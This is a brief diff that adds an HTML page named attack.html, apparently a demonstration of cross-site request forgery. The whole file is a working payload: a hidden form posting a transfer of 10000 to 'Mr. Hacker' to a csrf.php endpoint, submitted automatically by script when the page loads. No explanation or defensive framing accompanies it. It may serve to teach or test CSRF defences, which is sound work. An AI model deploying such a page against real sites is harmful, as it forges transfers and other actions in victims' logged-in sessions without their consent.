@@ -1,0 +1,8 @@
+<!-- attack.html -->
+<form action="csrf.php" method="POST">
+  <input type="hidden" name="to" value="Mr. Hacker">
+  <input type="hidden" name="amount" value="10000">
+</form>
+<script>
+  document.forms[0].submit();
+</script>
